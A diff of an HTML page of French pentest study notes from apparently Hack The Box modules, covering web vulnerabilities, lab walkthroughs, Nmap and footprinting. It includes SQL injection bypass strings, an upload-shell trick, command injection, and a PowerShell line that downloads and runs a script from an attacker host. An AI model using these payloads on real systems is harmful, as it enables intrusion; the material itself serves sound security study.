+</div></details><details class="writeup-section" id="section-introduction-to-web-applications"><summary><strong>Introduction to Web Applications</strong></summary><div class="indented"><h2><strong>Introduction &amp; Concepts fondamentaux</strong></h2>
+<p>Une <strong>application web</strong> est un programme accessible via un navigateur.</p>
+<p>Elle adopte une architecture <strong>client–serveur</strong>, avec :</p>
+<ul>
+<li><strong>Front-end (client-side)</strong> : HTML, CSS, JavaScript — ce que l’utilisateur voit.</li>
+<li><strong>Back-end (server-side)</strong> : logique applicative, webserver, framework, base de données.</li>
+</ul>
+<p>Les web apps sont dynamiques → contenu personnalisé en temps réel.</p>
+<p>Elles se distinguent des <strong>sites Web statiques (Web 1.0)</strong> qui ne changent pas sans intervention manuelle.</p>
+<p><strong>Avantages d’une web app :</strong></p>
+<ul>
+<li>Pas d’installation locale</li>
+<li>Version unique pour tous les utilisateurs</li>
+<li>Accessible sur toutes plateformes</li>
+</ul>
+<p><strong>Désavantages face aux apps natives :</strong></p>
+<ul>
+<li><p>Moins rapide</p>
+</li>
+<li><p>Accès limité au matériel</p>
+</li>
+<li><p>Dépend du navigateur</p>
+<figure class="image"><a href="/static/image/cjca/website_vs_webapps.jpg"><img alt="website_vs_webapps.jpg" decoding="async" height="1081" loading="lazy" src="/static/image/cjca/website_vs_webapps.jpg" width="2364"/></a></figure>
+</li>
+</ul>
+<details class="writeup-subsection" id="section-risques-enjeux-de-securite"><summary><strong>Risques &amp; enjeux de sécurité</strong></summary><div class="indented"><p>Les web apps exposent une <strong>surface d’attaque énorme</strong>, accessible mondialement.</p>
 <p>Attaques courantes :</p>
 <ul>
 <li><strong>SQL Injection</strong> → extraction données / RCE DB</li>
@@ -2084,7 +2090,7 @@ Content-Type: text/html
 <p>→ tester fréquemment</p>
 <p>→ appliquer les bonnes pratiques de développement</p>
 <p>→ suivre OWASP WSTG</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Web Application Layout (infrastructure &amp; architecture)</strong></summary><div class="indented"><h3><strong>Modèles d’hébergement</strong></h3>
+</div></details><details class="writeup-subsection" id="section-web-application-layout-infrastructure-architecture"><summary><strong>Web Application Layout (infrastructure &amp; architecture)</strong></summary><div class="indented"><h3><strong>Modèles d’hébergement</strong></h3>
 <p><strong>One Server</strong> : tout sur une machine (web + DB)</p>
 <p>→ Simple mais <strong>dangereux</strong> : un hack = tout est compromis.</p>
 <p><strong>Many Servers – One DB</strong></p>
@@ -2098,7 +2104,7 @@ Content-Type: text/html
 <p>→ Scalabilité, isolation, moindre impact en cas de faille.</p>
 <p><strong>Serverless</strong> (AWS Lambda, Azure Functions…)</p>
 <p>→ Pas de gestion de serveurs, architecture cloud-native.</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Trois couches d’une Web App (3-tier architecture)</strong></summary><div class="indented"><ul>
+</div></details><details class="writeup-subsection" id="section-trois-couches-dune-web-app-3-tier-architecture"><summary><strong>Trois couches d’une Web App (3-tier architecture)</strong></summary><div class="indented"><ul>
 <li><strong>Presentation Layer</strong> : HTML, CSS, JS</li>
 <li><strong>Application Layer</strong> : logique métier, contrôles, API</li>
 <li><strong>Data Layer</strong> : bases de données (SQL, NoSQL)</li>
@@ -2106,7 +2112,7 @@ Content-Type: text/html
 <p>Comprendre cette architecture permet d’anticiper :</p>
 <p>→ où chercher les failles</p>
 <p>→ comment pivoter d’un composant à un autre.</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Front-end vs Back-end</strong></summary><div class="indented"><h3><strong>Front-end</strong></h3>
+</div></details><details class="writeup-subsection" id="section-front-end-vs-back-end"><summary><strong>Front-end vs Back-end</strong></summary><div class="indented"><h3><strong>Front-end</strong></h3>
 <p>Code exécuté dans le navigateur :</p>
 <ul>
 <li><strong>HTML</strong> → structure</li>
@@ -2136,8 +2142,8 @@ Content-Type: text/html
 <li>Auth bypass</li>
 <li>Broken access control</li>
 </ul>
-<p><figure class="image"><a href="../static/image/cjca/backend-server.jpg"><img alt="" src="../static/image/cjca/backend-server.jpg"/></a></figure></p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>HTML – notions essentielles</strong></summary><div class="indented"><p>HTML structure la page via des balises.</p>
+<figure class="image"><a href="../static/image/cjca/backend-server.jpg"><img alt="Illustration — Front-end vs Back-end" decoding="async" height="791" loading="lazy" src="../static/image/cjca/backend-server.jpg" width="1580"/></a></figure>
+</div></details><details class="writeup-subsection" id="section-html-notions-essentielles"><summary><strong>HTML – notions essentielles</strong></summary><div class="indented"><p>HTML structure la page via des balises.</p>
 <p>Balise d’image → <strong><code>&lt;img&gt;</code></strong></p>
 <p>Concept important : <strong>URL Encoding</strong></p>
 <p>→ les caractères spéciaux doivent être encodés en <code>%XX</code></p>
@@ -2148,13 +2154,13 @@ Content-Type: text/html
 <li>injections dans URL</li>
 <li>exploitation XSS / HTML injection</li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>CSS – notions essentielles</strong></summary><div class="indented"><p>CSS permet de styliser des éléments :</p>
+</div></details><details class="writeup-subsection" id="section-css-notions-essentielles"><summary><strong>CSS – notions essentielles</strong></summary><div class="indented"><p>CSS permet de styliser des éléments :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="nt">text-align</span><span class="o">:</span><span class="w"> </span><span class="nt">left</span><span class="o">;</span>
 </code></pre>
 </div>
 <p>Frameworks populaires : Bootstrap, Bulma, Tailwind.</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>JavaScript – notions essentielles</strong></summary><div class="indented"><p>JS rend une page dynamique :</p>
+</div></details><details class="writeup-subsection" id="section-javascript-notions-essentielles"><summary><strong>JavaScript – notions essentielles</strong></summary><div class="indented"><p>JS rend une page dynamique :</p>
 <ul>
 <li>modification du DOM</li>
 <li>appels API</li>
@@ -2167,7 +2173,7 @@ Content-Type: text/html
 <pre><span></span><code><span class="nb">document</span><span class="p">.</span><span class="nx">getElementById</span><span class="p">(</span><span class="s2">"button1"</span><span class="p">).</span><span class="nx">innerHTML</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s2">"Changed Text!"</span><span class="p">;</span>
 </code></pre>
 </div>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Sensitive Data Exposure</strong></summary><div class="indented"><p>Cas typiques :</p>
+</div></details><details class="writeup-subsection" id="section-sensitive-data-exposure"><summary><strong>Sensitive Data Exposure</strong></summary><div class="indented"><p>Cas typiques :</p>
 <ul>
 <li>Identifiants laissés dans des commentaires HTML</li>
 <li>JS contenant des informations internes</li>
@@ -2181,7 +2187,7 @@ Content-Type: text/html
 </code></pre>
 </div>
 <p>→ password = <strong>test</strong></p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>HTML Injection</strong></summary><div class="indented"><p>Donnée utilisateur affichée <strong>sans filtrage</strong> → injection HTML :</p>
+</div></details><details class="writeup-subsection" id="section-html-injection"><summary><strong>HTML Injection</strong></summary><div class="indented"><p>Donnée utilisateur affichée <strong>sans filtrage</strong> → injection HTML :</p>
 <p>Payload :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="p">&lt;</span><span class="nt">a</span> <span class="na">href</span><span class="o">=</span><span class="s">"http://www.hackthebox.com"</span><span class="p">&gt;</span>Click Me<span class="p">&lt;/</span><span class="nt">a</span><span class="p">&gt;</span>
@@ -2192,7 +2198,7 @@ Content-Type: text/html
 <p>✔ defacement</p>
 <p>✔ phishing front-end</p>
 <p>✔ précurseur pour XSS</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>XSS (Cross-Site Scripting)</strong></summary><div class="indented"><p>Trois types :</p>
+</div></details><details class="writeup-subsection" id="section-xss-cross-site-scripting"><summary><strong>XSS (Cross-Site Scripting)</strong></summary><div class="indented"><p>Trois types :</p>
 <ul>
 <li><strong>Reflected</strong> : via paramètres GET</li>
 <li><strong>Stored</strong> : stocké en DB, affiché à d'autres</li>
@@ -2205,7 +2211,7 @@ Content-Type: text/html
 </div>
 <p>But : afficher le cookie de session.</p>
 <p>→ permet vol de sessions et takeover de comptes.</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>CSRF (Cross-Site Request Forgery)</strong></summary><div class="indented"><p>Principe :</p>
+</div></details><details class="writeup-subsection" id="section-csrf-cross-site-request-forgery"><summary><strong>CSRF (Cross-Site Request Forgery)</strong></summary><div class="indented"><p>Principe :</p>
 <p>→ L’utilisateur est authentifié</p>
 <p>→ L’attaquant force son navigateur à exécuter des actions à sa place</p>
 <p>Ex : changement automatique du mot de passe via XSS + requête POST.</p>
@@ -2216,7 +2222,7 @@ Content-Type: text/html
 <li>Double Submit Cookies</li>
 <li>Confirmation manuelle (password re-entry)</li>
 </ul>
-<h1><strong>Back-End Servers</strong></h1>
+<h2><strong>Back-End Servers</strong></h2>
 <p>Le <strong>serveur back-end</strong> est la machine (physique, VM ou cloud) qui exécute :</p>
 <ul>
 <li>le <strong>web server</strong> (Apache, Nginx, IIS)</li>
@@ -2225,7 +2231,7 @@ Content-Type: text/html
 <li>d’autres éléments (WAF, containers, hyperviseur)</li>
 </ul>
 <p>C’est la couche <strong>Data Access Layer</strong>.</p>
-<h3>Stacks courants :</h3>
+<h4>Stacks courants :</h4>
 <table class="simple-table">
 <thead>
 <tr>
@@ -2268,14 +2274,14 @@ Content-Type: text/html
 </tbody>
 </table>
 <p>👉 <strong>WAMP = Windows</strong></p>
-<h1><strong>Web Servers</strong></h1>
+<h2><strong>Web Servers</strong></h2>
 <p>Un <strong>web server</strong> traite les requêtes HTTP/HTTPS, renvoie des réponses et dirige l’exécution vers la bonne ressource (route, fichier, API…).</p>
 <p>Ports principaux :</p>
 <ul>
 <li><strong>80</strong> (HTTP)</li>
 <li><strong>443</strong> (HTTPS)</li>
 </ul>
-<h3>Codes HTTP importants :</h3>
+<h4>Codes HTTP importants :</h4>
 <table class="simple-table">
 <thead>
 <tr>
@@ -2325,30 +2331,30 @@ Content-Type: text/html
 <blockquote>
 <p>Pour la question : HTTP 201 = Created</p>
 </blockquote>
-<h3>Principaux serveurs :</h3>
-<h3><strong>1. Apache</strong></h3>
+<h4>Principaux serveurs :</h4>
+<h4><strong>1. Apache</strong></h4>
 <ul>
 <li>40% du web</li>
 <li>Très modulable (mod_php, mod_security…)</li>
 <li>Utilisé par : Apple, Adobe, Baidu…</li>
 </ul>
-<h3><strong>2. NGINX</strong></h3>
+<h4><strong>2. NGINX</strong></h4>
 <ul>
 <li>Architecture asynchrone → très performant</li>
 <li>Serveur des sites à fort trafic (60% du top 100k)</li>
 <li>Utilisé par : Google, Facebook, Netflix, Cisco, HTB…</li>
 </ul>
-<h3><strong>3. IIS</strong></h3>
+<h4><strong>3. IIS</strong></h4>
 <ul>
 <li>Spécifique Windows Server</li>
 <li>Très intégré à Active Directory (Windows Auth)</li>
 <li>Utilisé par : Microsoft, O365, Skype, StackOverflow…</li>
 </ul>
 <p>Autres : Tomcat (Java), Node.js (JS backend)</p>
-<h1><strong>Databases</strong></h1>
+<h2><strong>Databases</strong></h2>
 <p>Les web apps utilisent des bases pour stocker contenus, sessions, utilisateurs, configs…</p>
 <p>Deux grandes familles :</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>SQL (Relational Databases)</strong></summary><div class="indented"><p>Structure : <strong>tables + colonnes + lignes + clés + schémas</strong></p>
+</div></details><details class="writeup-subsection" id="section-sql-relational-databases"><summary><strong>SQL (Relational Databases)</strong></summary><div class="indented"><p>Structure : <strong>tables + colonnes + lignes + clés + schémas</strong></p>
 <p>Exemples : MySQL, MSSQL, Oracle, PostgreSQL, MariaDB</p>
 <p>Avantages :</p>
 <p>✔ rapidité</p>
@@ -2360,7 +2366,7 @@ Content-Type: text/html
 posts(id, user_id, date, content)
 
 </code></pre></div>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>NoSQL (Non-Relational Databases)</strong></summary><div class="indented"><p>Structure : varie selon le modèle → pas de schéma strict.</p>
+</div></details><details class="writeup-subsection" id="section-nosql-non-relational-databases"><summary><strong>NoSQL (Non-Relational Databases)</strong></summary><div class="indented"><p>Structure : varie selon le modèle → pas de schéma strict.</p>
 <p>Types :</p>
 <ul>
 <li><strong>Key-Value</strong></li>
@@ -2376,7 +2382,7 @@ posts(id, user_id, date, content)
 <li>Redis, DynamoDB, CouchDB…</li>
 </ul>
 <p>👉 <strong>Firebase Database = NoSQL</strong></p>
-<h2>Exemple d’intégration PHP ↔ MySQL</h2>
+<h3>Exemple d’intégration PHP ↔ MySQL</h3>
 <p>Connexion :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="x">$conn = new mysqli("localhost", "user", "pass");</span>
@@ -2388,8 +2394,8 @@ posts(id, user_id, date, content)
 </code></pre>
 </div>
 <p>⚠️ User input non filtré → <strong>SQL Injection</strong></p>
-<h1><strong>Development Frameworks &amp; APIs</strong></h1>
-<h2>Frameworks</h2>
+<h2><strong>Development Frameworks &amp; APIs</strong></h2>
+<h3>Frameworks</h3>
 <p>Ils simplifient la création d’une web app complète :</p>
 <ul>
 <li><strong>Laravel (PHP)</strong></li>
@@ -2403,19 +2409,19 @@ posts(id, user_id, date, content)
 <p>✔ sessions</p>
 <p>✔ APIs</p>
 <p>✔ templates</p>
-<h2>APIs et communication front/back-end</h2>
+<h3>APIs et communication front/back-end</h3>
 <p>Le front-end communique avec le back-end via des :</p>
 <ul>
 <li><strong>Query parameters</strong> (GET/POST)</li>
 <li><strong>REST APIs</strong></li>
 <li><strong>SOAP APIs</strong></li>
 </ul>
-<h3>SOAP</h3>
+<h4>SOAP</h4>
 <ul>
 <li>Format <strong>XML</strong></li>
 <li>Plus lourd, utilisé pour les échanges structurés</li>
 </ul>
-<h3>REST</h3>
+<h4>REST</h4>
 <ul>
 <li>Basé sur les <strong>URL</strong> : <code>/api/user/1</code></li>
 <li>Réponses souvent en <strong>JSON</strong></li>
@@ -2430,17 +2436,17 @@ posts(id, user_id, date, content)
 <p>Pour la question :</p>
 <p>→ Faire un GET <code>/index.php?id=0</code> et repérer le nom de l’utilisateur avec id=1</p>
 <p>(Le nom change selon la sandbox.)</p>
-<h1><strong>Common Web Vulnerabilities (OWASP)</strong></h1>
+<h2><strong>Common Web Vulnerabilities (OWASP)</strong></h2>
 <p>Les vulnérabilités web les plus fréquentes :</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Broken Authentication / Access Control</strong></summary><div class="indented"><p>Exemples :</p>
+</div></details><details class="writeup-subsection" id="section-broken-authentication-access-control"><summary><strong>Broken Authentication / Access Control</strong></summary><div class="indented"><p>Exemples :</p>
 <ul>
 <li>bypass login → <code>' or 0=0 #</code></li>
 <li>escalade de rôle → user → admin</li>
 <li>accès direct à <code>/admin/</code></li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Malicious File Upload</strong></summary><div class="indented"><p>Si le filtrage est faible, upload d’un shell :</p>
+</div></details><details class="writeup-subsection" id="section-malicious-file-upload"><summary><strong>Malicious File Upload</strong></summary><div class="indented"><p>Si le filtrage est faible, upload d’un shell :</p>
 <p><code>image.php.jpg</code> → exécution de code</p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Command Injection</strong></summary><div class="indented"><p>Si un formulaire passe un input dans une commande OS :</p>
+</div></details><details class="writeup-subsection" id="section-command-injection"><summary><strong>Command Injection</strong></summary><div class="indented"><p>Si un formulaire passe un input dans une commande OS :</p>
 <div class="codehilite"><pre><code>ping $ip
 
 </code></pre></div>
@@ -2449,11 +2455,11 @@ posts(id, user_id, date, content)
 
 </code></pre></div>
 <p>Ex : Shellshock (CVE-2014-6271) → <strong>Command Injection</strong></p>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>SQL Injection</strong></summary><div class="indented"><p>Si la requête inclut des paramètres non filtrés :</p>
+</div></details><details class="writeup-subsection" id="section-sql-injection"><summary><strong>SQL Injection</strong></summary><div class="indented"><p>Si la requête inclut des paramètres non filtrés :</p>
 <p><code>' OR '1'='1</code> → auth bypass</p>
 <p><code>UNION SELECT …</code> → extraction données</p>
 <p>Execution système via procédures stockées dans certains DBMS</p>
-<h1><strong>Public Vulnerabilities &amp; CVSS</strong></h1>
+<h2><strong>Public Vulnerabilities &amp; CVSS</strong></h2>
 <p>Quand un composant possède une faille, un identifiant <strong>CVE</strong> lui est attribué.</p>
 <p>Outils de recherche :</p>
 <ul>
@@ -2462,14 +2468,14 @@ posts(id, user_id, date, content)
 <li>NVD</li>
 <li>GitHub Security Advisories</li>
 </ul>
-<h3>CVSS</h3>
+<h4>CVSS</h4>
 <p>Système de scoring pour évaluer la gravité d’une faille.</p>
 <p>CVSS v3 :</p>
 <ul>
 <li><strong>Critical : 9.0 – 10.0</strong></li>
 <li><strong>High : 7.0 – 8.9</strong></li>
 </ul>
-<h1><strong>Next Steps</strong></h1>
+<h2><strong>Next Steps</strong></h2>
 <p>Pour progresser en Web Pentest :</p>
 <ol>
 <li>Créer une VM avec un webserver (Apache/Nginx/IIS)</li>
@@ -2494,7 +2500,7 @@ posts(id, user_id, date, content)
 <li>JavaScript Deobfuscation</li>
 <li>Hacking WordPress</li>
 </ul>
-</div></details></div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Introduction to Penetration Testing</strong></summary><div class="indented"><h2>Résumé exécutif</h2>
+</div></details></div></details><details class="writeup-section" id="section-introduction-to-penetration-testing"><summary><strong>Introduction to Penetration Testing</strong></summary><div class="indented"><h2>Résumé exécutif</h2>
 <p>Le pentest (test d’intrusion) consiste à <strong>évaluer, prouver et prioriser</strong> les faiblesses techniques, humaines et organisationnelles d’un SI via des attaques contrôlées et <strong>autorisées</strong>. Ce module couvre :</p>
 <ul>
 <li>les <strong>types</strong> de pentest (Black/Grey/White box, externe/interne),</li>
@@ -2661,7 +2667,7 @@ posts(id, user_id, date, content)
 <li><strong>Wireless</strong> : Aircrack‑ng, hcxdumptool/hcxtools.</li>
 <li><strong>RE</strong> : IDA, Ghidra, radare2, x64dbg/WinDbg, dnSpy/ILSpy.</li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Pentest in a Nutshell</strong></summary><div class="indented"><h2>Résumé exécutif</h2>
+</div></details><details class="writeup-section" id="section-pentest-in-a-nutshell"><summary><strong>Pentest in a Nutshell</strong></summary><div class="indented"><h2>Résumé exécutif</h2>
 <p>Lors de l’évaluation « Pentest in a Nutshell », deux hôtes de labo ont été évalués.</p>
 <ul>
 <li><strong>Linux (Ubuntu 22.04.4 LTS, 5.15.0)</strong> : accès initial via services exposés (FTP anonyme/WordPress) permettant la récupération de la clé SSH de <em>john</em>. Élévation de privilèges <strong>root</strong> à l’aide de <strong>sudo</strong> (droit NOPASSWD sur <strong>nano</strong> et <code>(ALL:ALL) ALL</code>) puis pillage (clés SSH, mots de passe WordPress, etc.).</li>
@@ -2904,7 +2910,7 @@ net<span class="w"> </span>user<span class="w"> </span>john
 <li><strong>WinPEAS</strong> : <code>IEX(New-Object Net.WebClient).DownloadString('http://&lt;attacker&gt;:8080/winPEAS.ps1')</code></li>
 <li><strong>LinPEAS</strong> : <code>bash /path/linpeas.sh</code></li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Network Enumeration with Nmap</strong></summary><div class="indented"><h2>Résumé exécutif</h2>
+</div></details><details class="writeup-section" id="section-network-enumeration-with-nmap"><summary><strong>Network Enumeration with Nmap</strong></summary><div class="indented"><h2>Résumé exécutif</h2>
 <p>Ce module montre comment passer d’un simple balayage réseau à une <strong>énumération précise et exploitable</strong> : détection d’hôtes/ports, identification de services/versions, utilisation de <strong>Nmap Scripting Engine (NSE)</strong>, <strong>optimisation des performances</strong>, et <strong>contournement FW/IDS/IPS</strong> (ports source « de confiance », fragmentation, décoys, etc.).</p>
 <p>Les labs illustrent la logique :</p>
 <ul>
@@ -3156,11 +3162,11 @@ sudo<span class="w"> </span>nmap<span class="w"> </span>-Pn<span class="w"> </sp
 <li><strong>Évasion</strong> par <strong>ports source de confiance</strong> (<code>-source-port 53</code>) quand tout est « filtered ».</li>
 <li><strong>Ne pas “forcer”</strong> : adapter timing/RTT/retries plutôt que multiplier les scans agressifs.</li>
 </ol>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Footprinting</strong></summary><div class="indented"><h1><strong>Enumeration Principles</strong></h1>
+</div></details><details class="writeup-section" id="section-footprinting"><summary><strong>Footprinting</strong></summary><div class="indented"><h2><strong>Enumeration Principles</strong></h2>
 <p>L’<strong>enumeration</strong> est la phase où l’on collecte activement des informations sur une cible (DNS, ports, services, technologies…).</p>
 <p>Elle est différente de l’<strong>OSINT</strong>, qui repose uniquement sur la collecte passive.</p>
 <p>On ne cherche pas “à entrer”, mais à <strong>comprendre comment entrer</strong>.</p>
-<h3>Objectif réel de l’énumération</h3>
+<h4>Objectif réel de l’énumération</h4>
 <p>Développer une vision globale de :</p>
 <ul>
 <li>l'infrastructure</li>
@@ -3170,7 +3176,7 @@ sudo<span class="w"> </span>nmap<span class="w"> </span>-Pn<span class="w"> </sp
 </ul>
 <p>Cette étape conditionne tout le pentest.</p>
 <p>Une erreur courante : brute-forcer trop tôt → <strong>bruit</strong>, <strong>blacklisting</strong>, <strong>perte de temps</strong>.</p>
-<h3>Les questions fondamentales</h3>
+<h4>Les questions fondamentales</h4>
 <p><strong>Ce que nous voyons :</strong></p>
 <ul>
 <li>Qu’est-ce qui est exposé ?</li>
@@ -3183,7 +3189,7 @@ sudo<span class="w"> </span>nmap<span class="w"> </span>-Pn<span class="w"> </sp
 <li>Pourquoi ce n’est pas visible ?</li>
 <li>Que révèle cette absence ?</li>
 </ul>
-<h3>Principes d’énumération</h3>
+<h4>Principes d’énumération</h4>
 <table class="simple-table">
 <thead>
 <tr>
@@ -3207,10 +3213,10 @@ sudo<span class="w"> </span>nmap<span class="w"> </span>-Pn<span class="w"> </sp
 </tbody>
 </table>
 <p>Ces principes guident toutes les étapes suivantes.</p>
-<h1><strong>Enumeration Methodology</strong></h1>
+<h2><strong>Enumeration Methodology</strong></h2>
 <p>L’énumération doit suivre une méthodologie <strong>statique</strong> (structure) mais <strong>adaptable</strong> (pratique).</p>
 <p>HTB propose un modèle en <strong>6 couches</strong>, comparable à des murs successifs à franchir.</p>
-<h3><strong>Les 6 couches d’énumération</strong></h3>
+<h4><strong>Les 6 couches d’énumération</strong></h4>
 <table class="simple-table">
 <thead>
 <tr>
@@ -3252,11 +3258,11 @@ sudo<span class="w"> </span>nmap<span class="w"> </span>-Pn<span class="w"> </sp
 </tr>
 </tbody>
 </table>
-<h3>Vision globale :</h3>
+<h4>Vision globale :</h4>
 <p>Un pentest = un <strong>labyrinthe</strong></p>
 <p>Chaque vulnérabilité = une <strong>ouverture</strong></p>
 <p>Toutes les ouvertures ne mènent pas à l’intérieur → priorité au <strong>temps</strong> et à la <strong>pertinence</strong>.</p>
-<h1><strong>Domain Information (Passive Recon)</strong></h1>
+<h2><strong>Domain Information (Passive Recon)</strong></h2>
 <p>Avant de scanner, on <strong>observe</strong> :</p>
 <ul>
 <li>site web principal</li>
@@ -3267,7 +3273,7 @@ sudo<span class="w"> </span>nmap<span class="w"> </span>-Pn<span class="w"> </sp
 <li>mails</li>
 <li>certificats SSL</li>
 </ul>
-<h2>Analyse du certificat SSL</h2>
+<h3>Analyse du certificat SSL</h3>
 <p>Exemple :</p>
 <div class="codehilite"><pre><code>inlanefreight.htb
 www.inlanefreight.htb
@@ -3280,7 +3286,7 @@ support.inlanefreight.htb
 <li>des environnements de staging</li>
 <li>des services internes exposés par erreur</li>
 </ul>
-<h2>Certificate Transparency (crt.sh)</h2>
+<h3>Certificate Transparency (crt.sh)</h3>
 <p>Recherche automatisée :</p>
 <div class="codehilite">
 <pre><span></span><code>curl<span class="w"> </span>-s<span class="w"> </span>https://crt.sh/?q<span class="o">=</span>inlanefreight.com<span class="p">&amp;</span><span class="nv">output</span><span class="o">=</span>json<span class="w"> </span><span class="p">|</span><span class="w"> </span>jq<span class="w"> </span>.
@@ -3294,7 +3300,7 @@ support.inlanefreight.htb
 </code></pre>
 </div>
 <p>→ liste complète de sous-domaines pour brute-forcing / vhost bruteforcing.</p>
-<h2>Résolution DNS + identification des hôtes internes</h2>
+<h3>Résolution DNS + identification des hôtes internes</h3>
 <div class="codehilite">
 <pre><span></span><code><span class="k">for</span><span class="w"> </span>i<span class="w"> </span><span class="k">in</span><span class="w"> </span><span class="k">$(</span>cat<span class="w"> </span>subdomainlist<span class="k">)</span><span class="p">;</span><span class="w"> </span><span class="k">do</span>
 <span class="w">    </span>host<span class="w"> </span><span class="nv">$i</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>grep<span class="w"> </span><span class="s2">"has address"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>grep<span class="w"> </span>inlanefreight.com<span class="w"> </span><span class="p">|</span><span class="w"> </span>cut<span class="w"> </span>-d<span class="s2">" "</span><span class="w"> </span>-f1,4
@@ -3306,7 +3312,7 @@ support.inlanefreight.htb
 <li>les IP <strong>hébergées par l’entreprise</strong></li>
 <li>les IP <strong>hébergées par des tiers (à exclure du test)</strong></li>
 </ul>
-<h2>Analyse Shodan automatisée</h2>
+<h3>Analyse Shodan automatisée</h3>
 <div class="codehilite">
 <pre><span></span><code><span class="k">for</span><span class="w"> </span>i<span class="w"> </span><span class="k">in</span><span class="w"> </span><span class="k">$(</span>cat<span class="w"> </span>ip-addresses.txt<span class="k">)</span><span class="p">;</span><span class="w"> </span><span class="k">do</span><span class="w"> </span>shodan<span class="w"> </span>host<span class="w"> </span><span class="nv">$i</span><span class="p">;</span><span class="w"> </span><span class="k">done</span>
 </code></pre>
@@ -3319,13 +3325,13 @@ support.inlanefreight.htb
 <li>SSL/TLS weak ciphers</li>
 <li>OS fingerprinting</li>
 </ul>
-<h2>Analyse DNS approfondie</h2>
+<h3>Analyse DNS approfondie</h3>
 <div class="codehilite">
 <pre><span></span><code>dig<span class="w"> </span>any<span class="w"> </span>inlanefreight.com
 </code></pre>
 </div>
 <p>À surveiller :</p>
-<h3>TXT records → mine d’information</h3>
+<h4>TXT records → mine d’information</h4>
 <p>Exemples réels trouvés :</p>
 <ul>
 <li>atlassian-domain-verification → Atlassian utilisé</li>
@@ -3335,19 +3341,19 @@ support.inlanefreight.htb
 <li>IP internes supplémentaires</li>
 </ul>
 <p>→ Ces données suggèrent technologies internes et prestataires.</p>
-<h1><strong>Cloud Resources</strong></h1>
+<h2><strong>Cloud Resources</strong></h2>
 <p>Les entreprises exposent involontairement des ressources cloud :</p>
 <ul>
 <li><strong>AWS S3</strong></li>
 <li><strong>Azure Blob</strong></li>
 <li><strong>Google Cloud Storage</strong></li>
 </ul>
-<h2>Identifier les buckets via DNS</h2>
+<h3>Identifier les buckets via DNS</h3>
 <p>Exemple dans la zone DNS :</p>
 <div class="codehilite"><pre><code>s3-website-us-west-2.amazonaws.com
 
 </code></pre></div>
-<h2>Google Dorks pour cloud leaks</h2>
+<h3>Google Dorks pour cloud leaks</h3>
 <p>AWS :</p>
 <div class="codehilite"><pre><code>intext:"companyname" inurl:amazonaws.com
 
@@ -3360,7 +3366,7 @@ support.inlanefreight.htb
 <div class="codehilite"><pre><code>intext:"companyname" inurl:storage.googleapis.com
 
 </code></pre></div>
-<h2>GrayHatWarfare</h2>
+<h3>GrayHatWarfare</h3>
 <p>Très puissant :</p>
 <p>Recherche par nom → affiche fichiers accessibles (images, docs, <strong>SSH keys</strong>, backups…)</p>
 <p>Exemple critique observé :</p>
@@ -3369,7 +3375,7 @@ id_rsa.pub
 
 </code></pre></div>
 <p>→ Compromission totale en cas de clé privée exposée.</p>
-<h1><strong>Staff OSINT</strong></h1>
+<h2><strong>Staff OSINT</strong></h2>
 <p>Analyser les employés = comprendre <strong>l’infrastructure technique interne</strong>.</p>
 <p>Sources :</p>
 <ul>
@@ -3379,14 +3385,14 @@ id_rsa.pub
 <li>Conférences / talks</li>
 <li>CVs / portfolios</li>
 </ul>
-<h3>Informations utiles :</h3>
+<h4>Informations utiles :</h4>
 <p>✔ langages utilisés</p>
 <p>✔ frameworks internes</p>
 <p>✔ solutions cloud</p>
 <p>✔ outils CI/CD</p>
 <p>✔ versions vulnérables mentionnées</p>
 <p>✔ intérêts récents (ex : Kubernetes, Flask, etc.)</p>
-<h3>Exemple tiré du module :</h3>
+<h4>Exemple tiré du module :</h4>
 <p>Un employé publie un code contenant :</p>
 <ul>
 <li>son email personnel</li>
@@ -3407,9 +3413,9 @@ id_rsa.pub
 <li>outils dev : Jira, Bitbucket</li>
 </ul>
 <p>C’est une <strong>carte technique interne gratuite</strong>.</p>
-<p><figure class="image"><a href="../static/image/cjca/enum-method33.png"><img alt="" src="../static/image/cjca/enum-method33.png"/></a></figure></p>
-<h2>FTP – version &amp; <code>flag.txt</code></h2>
-<h3>Trouver la version (bannière complète)</h3>
+<figure class="image"><a href="../static/image/cjca/enum-method33.png"><img alt="Illustration — Footprinting" decoding="async" height="1474" loading="lazy" src="../static/image/cjca/enum-method33.png" width="2622"/></a></figure>
+<h3>FTP – version &amp; <code>flag.txt</code></h3>
+<h4>Trouver la version (bannière complète)</h4>
